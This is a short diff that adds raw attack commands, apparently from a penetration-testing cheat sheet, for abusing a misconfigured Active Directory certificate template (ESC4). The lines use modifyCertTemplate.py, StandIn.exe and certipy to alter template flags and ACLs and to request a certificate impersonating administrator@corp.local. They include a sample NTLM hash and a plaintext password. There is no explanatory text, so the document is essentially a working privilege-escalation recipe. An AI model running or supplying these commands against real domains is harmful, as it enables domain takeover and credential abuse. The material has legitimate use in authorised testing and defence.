@@ -1,0 +1,7 @@
+python3 modifyCertTemplate.py domain.local/user -k -no-pass -template user -dc-ip 10.10.10.10 -get-acl
+python3 modifyCertTemplate.py domain.local/user -k -no-pass -template user -dc-ip 10.10.10.10 -add enrollee_supplies_subject -property mspki-Certificate-Name-Flag
+C:\>StandIn.exe --adcs --filter WebServer --ess --add
+python3 modifyCertTemplate.py domain.local/user -k -no-pass -template user -dc-ip 10.10.10.10 -value 0 -property mspki-Certificate-Name-Flag
+certipy template 'corp.local/johnpc$@ca.corp.local' -hashes :fc525c9683e8fe067095ba2ddc971889 -template 'ESC4' -save-old
+certipy req 'corp.local/john:Passw0rd!@ca.corp.local' -ca 'corp-CA' -template 'ESC4' -alt 'administrator@corp.local'
+certipy template 'corp.local/johnpc$@ca.corp.local' -hashes :fc525c9683e8fe067095ba2ddc971889 -template 'ESC4' -configuration ESC4.json
